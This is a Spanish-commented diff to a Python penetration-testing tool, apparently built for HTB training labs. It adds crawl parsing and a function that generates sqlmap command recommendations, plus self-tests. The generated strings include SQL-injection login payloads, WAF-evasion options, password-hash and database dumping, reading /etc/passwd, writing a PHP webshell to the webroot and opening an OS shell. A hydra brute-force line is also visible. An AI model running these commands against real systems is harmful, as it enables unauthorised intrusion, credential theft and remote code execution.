@@ -160,7 +160,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.7.0"
+__version__ = "2.8.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -5144,12 +5144,56 @@ def _lfi_probe(base_url, script, param, host=None, timeout=8):
     return None
 
 
+# Extensiones de recursos ESTÁTICOS: una URL con ?query= sobre uno de estos (p. ej. un
+# cache-buster 'app.js?v=9' o 'style.css?123') NO es un punto de inyección SQL útil, así que
+# no cuenta como candidato a SQLi GET. Lo demás (.php/.asp/.jsp/.cgi, sin extensión, APIs...) sí.
+_STATIC_EXT = frozenset(
+    "js mjs css png jpg jpeg gif svg svgz ico webp bmp tif tiff woff woff2 ttf eot otf "
+    "map mp4 mp3 wav avi mov webm ogg pdf zip gz tgz tar rar 7z".split())
+
+
+def _url_has_sqli_param(u):
+    """¿URL con query string (?x=...) sobre un recurso NO estático? → candidato a SQL injection
+    por parámetro GET. Puro/tolerante (nunca lanza): una URL rara devuelve False, no rompe el crawl."""
+    import urllib.parse
+    try:
+        sp = urllib.parse.urlsplit(u)
+    except ValueError:
+        return False
+    if not sp.query or "=" not in sp.query:
+        return False
+    last = sp.path.rsplit("/", 1)[-1]
+    ext = last.rsplit(".", 1)[-1].lower() if "." in last else ""
+    return ext not in _STATIC_EXT
+
+
 def _parse_katana_jsonl(out):
     """URLs/endpoints reales descubiertos por katana (jsonl, -or -ob: sin cuerpo/raw)
     + cuáles tenían formularios (-fx). Tolerante a líneas rotas/no-JSON (nunca lanza
-    — puro, testable sin red). Esquema real: la URL vive en request.endpoint, los
-    formularios (si los hay) en response.forms."""
-    urls, forms = [], []
+    — puro, testable sin red). Esquema REAL (confirmado en el código Go de katana,
+    pkg/navigation): la URL vive en request.endpoint; los formularios en response.forms
+    (cada Form = {method, action, enctype, parameters[]}, parameters = nombres de campo);
+    las peticiones XHR/fetch capturadas (sobre todo con -headless) en response.xhr_requests
+    (cada una es un Request con endpoint/method/body). Devuelve:
+      urls         — todas las URLs/endpoints (incluye los de XHR)
+      forms        — URLs de página que traían algún formulario
+      params       — URLs con parámetros GET sobre recurso NO estático (candidatos a SQLi)
+      form_details — {method, action, parameters, enctype} de cada formulario Y de cada XHR
+                     POST con body form-encoded, para construir el --data / -r de sqlmap."""
+    import urllib.parse
+    urls, forms, params, form_details = [], [], [], []
+    seen_fd = set()
+
+    def _add_form(method, raw_action, page_url, params_list, enctype=""):
+        action = urllib.parse.urljoin(page_url, raw_action) if raw_action else page_url
+        fp = [str(p) for p in params_list if p] if isinstance(params_list, list) else []
+        key = (action, tuple(fp), (method or "").upper())
+        if key in seen_fd:
+            return
+        seen_fd.add(key)
+        form_details.append({"method": (method or "").upper(), "action": action,
+                             "parameters": fp, "enctype": str(enctype or "")})
+
     for line in (out or "").splitlines():
         line = line.strip()
         if not line.startswith("{"):
@@ -5158,13 +5202,39 @@ def _parse_katana_jsonl(out):
             d = json.loads(line)
         except json.JSONDecodeError:
             continue
-        u = (d.get("request") or {}).get("endpoint")
-        if not u:
-            continue
-        urls.append(u)
-        if (d.get("response") or {}).get("forms"):
-            forms.append(u)
-    return {"urls": sorted(set(urls)), "forms": sorted(set(forms))}
+        req = d.get("request") or {}
+        resp = d.get("response") or {}
+        u = req.get("endpoint")
+        if u:
+            urls.append(u)
+            if _url_has_sqli_param(u):
+                params.append(u)
+            fobjs = resp.get("forms")
+            if fobjs:
+                forms.append(u)
+                if isinstance(fobjs, list):
+                    for f in fobjs:
+                        if isinstance(f, dict):
+                            _add_form(f.get("method"), f.get("action") or "", u,
+                                      f.get("parameters") or [], f.get("enctype"))
+        # XHR/fetch que katana capturó (sobre todo con -headless): endpoints dinámicos que el
+        # crawl estático no ve. Cada uno es un Request (endpoint/method/body) → candidatos extra.
+        for x in (resp.get("xhr_requests") or []):
+            if not isinstance(x, dict):
+                continue
+            xu = x.get("endpoint")
+            if not xu:
+                continue
+            urls.append(xu)
+            if _url_has_sqli_param(xu):
+                params.append(xu)
+            xbody = x.get("body") or ""
+            if (x.get("method") or "").upper() == "POST" and "=" in xbody and not xbody.lstrip().startswith("{"):
+                xparams = [kv.split("=", 1)[0] for kv in xbody.split("&") if "=" in kv and kv.split("=", 1)[0]]
+                if xparams:
+                    _add_form("POST", xu, xu, xparams)
+    return {"urls": sorted(set(urls)), "forms": sorted(set(forms)),
+            "params": sorted(set(params)), "form_details": form_details}
 
 
 def _wordlist_recos(url, forms=None, emails=None):
@@ -5212,6 +5282,119 @@ def _wordlist_recos(url, forms=None, emails=None):
             f"hydra -L users.txt -P cewl.txt {pu.hostname or url} -s {_fport}{_ssl} http-post-form "
             f"\"{_fpath}:username=^USER^&password=^PASS^:F=credenciales inválidas\"   # brute del login que "
             "vio katana, con la wordlist a medida (ajusta ruta/campos/mensaje de error al formulario real)")
+    return recos
+
+
+def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, limit=5):
+    """Recomendaciones de sqlmap para los puntos de inyección que el crawl (--crawl/katana) ya
+    destapó: URLs con parámetros GET y formularios POST. SOLO recomienda — NUNCA ejecuta sqlmap
+    ni ninguna consulta SQL (puro: devuelve una lista de strings, cero red/subprocesos). Cubre el
+    flujo completo de los módulos HTB 'SQL Injection Fundamentals' + 'SQLMap Essentials':
+      1) detección por GET y por formulario POST (campos reales, token anti-CSRF, login→payloads OR),
+      2) petición autenticada/compleja con -r (Burp) y cookie injection,
+      3) tuning/evasión cuando no detecta (--level/--risk/--technique/--parse-errors/--tamper/--dbms),
+      4) enumeración SOLO si confirma (banner/current-*/is-dba/passwords/schema/search/dump),
+      5) explotación del SO SOLO si es DBA (--file-read/--file-write/--os-shell).
+    --random-agent de serie (evita la blacklist del User-Agent por defecto de sqlmap). Caps a `limit`
+    los puntos concretos (GET/POST) para no inundar; las líneas de escalada se emiten una sola vez."""
+    recos = []
+    param_urls = param_urls or []
+    form_details = form_details or []
+    forms = forms or []
+
+    # 1) Parámetros GET: cada URL con ?x= que vio el crawl es un punto de inyección candidato.
+    for u in param_urls[:limit]:
+        recos.append(
+            f'sqlmap -u "{u}" --batch --random-agent   # SQLi en los parámetros GET de esta URL que vio '
+            "katana (--batch: sin preguntas; --random-agent: evita la blacklist del User-Agent de sqlmap). "
+            "A mano: añade ' al valor → ¿error SQL? = candidato. -p <param> fija un parámetro concreto")
+
+    # 2) Formularios POST con campos reales → --data con cada campo. Marca token anti-CSRF y detecta logins.
+    seen_data = set()
+    for fd in form_details[:limit]:
+        action = fd.get("action") or base_url or ""
+        fp = [p for p in (fd.get("parameters") or []) if p]
+        if not action or not fp:
+            continue
+        data = "&".join(f"{p}=1" for p in fp)
+        if data in seen_data:
+            continue
+        seen_data.add(data)
+        csrf = next((p for p in fp if re.search(r"csrf|xsrf|token", p, re.I)), None)
+        extra = f' --csrf-token="{csrf}"' if csrf else ""
+        login = (any(re.search(r"user|email|login|name", p, re.I) for p in fp)
+                 and any(re.search(r"pass|pwd", p, re.I) for p in fp))
+        tips = []
+        if login:
+            tips.append("login: --risk=3 (payloads OR) y a mano ' or '1'='1 (o admin' -- -) en user/pass")
+        if csrf:
+            tips.append("si el token se renueva por página: añade --csrf-url=<url_del_formulario>")
+        if "multipart" in (fd.get("enctype") or "").lower():
+            tips.append("form multipart: mejor captúralo con Burp y pásalo con -r (sqlmap maneja multipart mejor)")
+        tip = "; ".join(tips) or "ajusta los valores si la app espera un formato concreto"
+        recos.append(
+            f'sqlmap -u "{action}" --data "{data}" --batch --random-agent{extra}   # SQLi en el formulario '
+            f"POST con los campos reales que vio katana — {tip}")
+
+    # 3) Hubo formularios pero katana no nos dio sus campos → que sqlmap recorra el sitio y los pruebe él.
+    if forms and not any(fd.get("parameters") for fd in form_details):
+        base = base_url or forms[0]
+        recos.append(
+            f'sqlmap -u "{base}" --crawl=2 --forms --batch --random-agent   # katana vio formularios pero no '
+            "sus campos: que sqlmap recorra el sitio y pruebe SQLi en los formularios/parámetros que encuentre")
+
+    # Sin ningún punto concreto no hay nada que escalar.
+    if not recos:
+        return recos
+
+    # Ancla para las líneas compartidas: un spec -u válido del primer candidato (GET > form con campos > forms).
+    if param_urls:
+        anchor = f'-u "{param_urls[0]}"'
+    elif any(fd.get("parameters") for fd in form_details):
+        fd0 = next(fd for fd in form_details if fd.get("parameters"))
+        _d = "&".join(f"{p}=1" for p in fd0["parameters"] if p)
+        anchor = f'-u "{fd0.get("action") or base_url}" --data "{_d}"'
+    elif forms:
+        anchor = f'-u "{base_url or forms[0]}" --forms'
+    else:
+        anchor = f'-u "{base_url or ""}"'
+
+    # 4) Endpoints tras login / con token / APIs JSON: captura la petición entera con Burp (-r), o marca cookie/JSON.
+    recos.append(
+        "sqlmap -r request.txt --batch --random-agent   # endpoints tras login o con token anti-CSRF: captura la "
+        "petición con Burp (botón derecho → Copy to file; trae cookies de sesión y headers) y pásala entera. "
+        'Cookie injection: --cookie="id=1*" (el * marca dónde inyectar). API JSON: --data \'{"id":1}\' '
+        "(sqlmap detecta el JSON solo y prueba cada campo)")
+
+    # 5) Si no detecta de primeras — rama 1: sube boundaries/vectores, enseña el error del DBMS, fuerza técnica, evade WAF.
+    recos.append(
+        f'sqlmap {anchor} --batch --level=5 --risk=3 --parse-errors   # si no detecta nada: amplía boundaries/'
+        "vectores (los payloads OR del login SOLO se prueban con --risk=3) y enseña el error del DBMS; fuerza "
+        "técnica con --technique=BEU; con WAF: --tamper=space2comment,between,randomcase (o --skip-waf); motor "
+        "conocido: --dbms=MySQL|MSSQL|PostgreSQL|Oracle|SQLite")
+
+    # 5b) Rama 2 (afinado manual): boundary raro o filtro de palabras → probar A MANO en el navegador antes que a ciegas.
+    recos.append(
+        f'sqlmap {anchor} --batch --prefix="\')" --suffix="-- -"   '
+        "# si ni --level=5 detecta: boundary NO estándar → cierra el valor A MANO en el navegador mirando el error "
+        "SQL y pásalo con --prefix/--suffix; si AND/OR está filtrado → tira de UNION (--technique=U, o a mano "
+        'id=0 UNION SELECT 1,2,3,...). Enumeración rota en tablas pequeñas: --sql-query="SELECT id,content FROM <tabla>". '
+        "Tras cambiar opciones re-testea limpio con --flush-session; si el endpoint responde != 200 con auth: --ignore-code=401")
+
+    # 6) Enumeración — SOLO tras confirmar la SQLi (sqlmap reutiliza la sesión, no vuelve a detectar).
+    recos.append(
+        f'sqlmap {anchor} --batch --banner --current-user --current-db --is-dba --users --passwords --privileges   # SOLO '
+        "si confirma: versión/usuario/BD actual, si es DBA, usuarios del DBMS y sus hashes (los crackea solo con su "
+        "diccionario) y privilegios. Estructura: --schema; localizar: --search -C pass / --search -T user; volcar: --dbs "
+        "→ -D <db> --tables → -D <db> -T <tabla> --columns → --dump (-C col1,col2 / --where / --dump-format=sqlite); todo: --all")
+
+    # 7) Explotación del SO — SOLO si el usuario de la BD es DBA (lectura/escritura de ficheros → RCE).
+    recos.append(
+        f'sqlmap {anchor} --batch --is-dba --file-read "/etc/passwd"   # SOLO si --is-dba=True: lee ficheros del host; '
+        "webshell: --file-write shell.php --file-dest /var/www/html/sh.php (webroot de Apache); shell directa: --os-shell "
+        '(un comando: --os-cmd="id"; --technique=E si UNION no da salida; en MSSQL tira de xp_cmdshell). PHP+MySQL suele '
+        "bloquear stacked queries → si --os-shell falla, cae a --file-write de una webshell en el webroot")
+
     return recos
 
 
@@ -5773,6 +5956,30 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                 # palabras; Username Anarchy/CUPP perfilan usuario/contraseña) y cerrar con hydra contra
                 # el login que vio katana. Ver _wordlist_recos / módulo HTB 'Custom Wordlists'.
                 res["next"] += _wordlist_recos(url, crawled["forms"], all_emails)
+                # SQL injection (SOLO recomienda sqlmap, NUNCA lo ejecuta ni lanza consultas): los
+                # parámetros GET que vio el crawl + los 'script.php?param=' escondidos DENTRO del JS
+                # (que katana no visita solo) son puntos de inyección candidatos; los formularios POST,
+                # también. Ver _sqli_recos / módulos HTB 'SQL Injection Fundamentals' + 'SQLMap Essentials'.
+                import urllib.parse as _up
+                get_cands = list(crawled["params"])
+                for _script, _param in js_params[:20]:
+                    _cand = _up.urljoin(url, f"{_script}?{_param}=1")
+                    if _cand not in get_cands:
+                        get_cands.append(_cand)
+                if get_cands:
+                    res["findings"].append(("info",
+                        f"Katana {port}: {len(get_cands)} endpoint(s) con parámetros GET — candidatos a "
+                        "SQL injection (sqlmap recomendado en los pasos, NO ejecutado)"))
+                res["next"] += _sqli_recos(get_cands, crawled["form_details"], crawled["forms"], base_url=url)
+                # Crawl MÁS PROFUNDO opt-in: el crawl por defecto (-d 2, sin navegador) no ejecuta JS ni
+                # captura XHR/fetch. En apps JS-heavy/SPA (hay formularios o NO salió ningún parámetro GET)
+                # merece la pena recomendar un segundo crawl headless: ejecuta JS y llena response.xhr_requests
+                # (endpoints de API que el estático no ve) → más superficie que pasar a sqlmap. Solo se recomienda.
+                if crawled["forms"] or not get_cands:
+                    res["next"].append(
+                        f"katana -u {url} -headless -jc -fx -kf all -d 3 -mdp 60 -or -ob -silent -jsonl -timeout 15   "
+                        "# crawl MÁS PROFUNDO con navegador real: ejecuta JS y captura XHR/fetch (endpoints de "
+                        "APIs/SPAs que el crawl estático no ve) → reaparecen más params/formularios para sqlmap")
                 # LFI confirmado contra parámetros vistos DENTRO del JS (ver _extract_js_params):
                 # katana no ejecuta JS, así que 'script.php?param=' solo como string literal
                 # nunca se visita como URL por sí solo — caso real: index.php?referer= hallado
@@ -17784,6 +17991,63 @@ def selftest():
     _wrp = _wordlist_recos("http://x.com/", ["http://x.com:99999/bad"])
     _hyp = [r for r in _wrp if r.startswith("hydra ")][0]
     assert "x.com -s 80 http-post-form" in _hyp and "-S" not in _hyp
+    # --crawl → SQL injection (sqlmap SOLO recomendado, NUNCA ejecutado): el parser saca también
+    # 'params' (URLs con ?x= sobre recurso NO estático) y 'form_details' (method/action/campos).
+    _kjson_sqli = "\n".join([
+        json.dumps({"request": {"endpoint": "http://x.com/product.php?id=5"}, "response": {"status_code": 200}}),
+        json.dumps({"request": {"endpoint": "http://x.com/style.css?v=9"}, "response": {"status_code": 200}}),
+        json.dumps({"request": {"endpoint": "http://x.com/app.js?cache=1"}, "response": {"status_code": 200}}),
+        json.dumps({"request": {"endpoint": "http://x.com/login"},
+                    "response": {"status_code": 200, "forms": [{"method": "POST", "action": "/login",
+                                 "parameters": ["username", "password", "csrf_token"]}]}}),
+    ])
+    _ksq = _parse_katana_jsonl(_kjson_sqli)
+    assert _ksq["params"] == ["http://x.com/product.php?id=5"]   # .css?v=/.js?cache= estáticos se filtran
+    assert _ksq["form_details"][0]["action"] == "http://x.com/login"   # action relativa resuelta contra la página
+    assert _ksq["form_details"][0]["parameters"] == ["username", "password", "csrf_token"]
+    _sq = _sqli_recos(_ksq["params"], _ksq["form_details"], _ksq["forms"], base_url="http://x.com/")
+    # GET: una línea 'sqlmap -u "<url>"' por cada URL con parámetros (sin --data), con --batch
+    _get = [r for r in _sq if r.startswith('sqlmap -u "http://x.com/product.php?id=5"') and "--data" not in r]
+    assert _get and "--batch" in _get[0] and "--random-agent" in _get[0]
+    # POST: --data con los campos REALES, token anti-CSRF marcado y login detectado (--risk=3)
+    _post = [r for r in _sq if "--data" in r and "username=1&password=1&csrf_token=1" in r][0]
+    assert '--csrf-token="csrf_token"' in _post and "--risk=3" in _post
+    # escalada de enumeración una sola vez (banner/current-db + cadena --dbs→--tables→--dump) + --passwords/--schema
+    assert sum(1 for r in _sq if "--current-db" in r) == 1
+    assert any("--current-db" in r and "--dump" in r and "--tables" in r for r in _sq)
+    assert any("--passwords" in r and "--schema" in r and "--search" in r and "--columns" in r for r in _sq)
+    # petición completa con -r (Burp), cookie injection con * y API JSON (todo recomendado, no ejecutado)
+    assert any(r.startswith("sqlmap -r request.txt") for r in _sq)
+    assert any('--cookie="id=1*"' in r for r in _sq) and any('{"id":1}' in r for r in _sq)
+    # rama 1 (no detecta → level/risk/técnica/WAF/dbms) y rama 2 (afinado manual: prefix/suffix, UNION, sql-query)
+    assert any("--level=5 --risk=3" in r and "--technique=BEU" in r and "--dbms=" in r for r in _sq)
+    assert any("--prefix=" in r and "--suffix=" in r and "--technique=U" in r and "--sql-query=" in r
+               and "--flush-session" in r for r in _sq)
+    # explotación del SO SOLO si es DBA: lectura de ficheros / webshell / os-shell / os-cmd (recomendado, nunca ejecutado)
+    assert any("--file-read" in r and "--file-write" in r and "--os-shell" in r and "--os-cmd" in r for r in _sq)
+    # NADA se ejecuta: todo son strings de recomendación que empiezan por 'sqlmap '
+    assert all(r.startswith("sqlmap ") for r in _sq)
+    # sin candidatos → sin recomendaciones
+    assert _sqli_recos([], [], []) == []
+    # formularios SIN campos (katana no los dio) → recomienda que sqlmap recorra el sitio (--crawl --forms)
+    _sqf = _sqli_recos([], [{"method": "POST", "action": "http://x.com/a", "parameters": []}],
+                       ["http://x.com/a"], base_url="http://x.com/")
+    assert any("--crawl=2 --forms" in r for r in _sqf) and not any('--data "' in r for r in _sqf)
+    # form MULTIPART (enctype) → la línea POST aconseja capturar con -r; token con infijo → --csrf-token + --csrf-url
+    _sqm = _sqli_recos([], [{"method": "POST", "action": "http://x.com/up", "enctype": "multipart/form-data",
+                             "parameters": ["file", "__RequestVerificationToken"]}], ["http://x.com/up"])
+    _pm = [r for r in _sqm if "--data" in r][0]
+    assert "multipart" in _pm and '--csrf-token="__RequestVerificationToken"' in _pm and "--csrf-url=" in _pm
+    # XHR/fetch del crawl headless (response.xhr_requests): endpoints dinámicos → params + form POST por el body
+    _kxhr = _parse_katana_jsonl("\n".join([
+        json.dumps({"request": {"endpoint": "http://x.com/app"},
+                    "response": {"status_code": 200, "xhr_requests": [
+                        {"method": "GET", "endpoint": "http://x.com/api/v1/user?id=7"},
+                        {"method": "POST", "endpoint": "http://x.com/api/v1/login", "body": "user=a&pass=b"}]}}),
+    ]))
+    assert "http://x.com/api/v1/user?id=7" in _kxhr["params"]            # XHR GET con ?id= → candidato SQLi
+    assert any(fd["action"] == "http://x.com/api/v1/login" and fd["parameters"] == ["user", "pass"]
+               for fd in _kxhr["form_details"])                          # XHR POST form-encoded → form_details
     # --nuclei: parseo del jsonl (tolerante a líneas no-JSON) + orden/mapeo de severidad
     _nuclei_jsonl = "\n".join([
         json.dumps({"template-id": "tls-version", "info": {"name": "TLS", "severity": "low"}, "matched-at": "x:443"}),
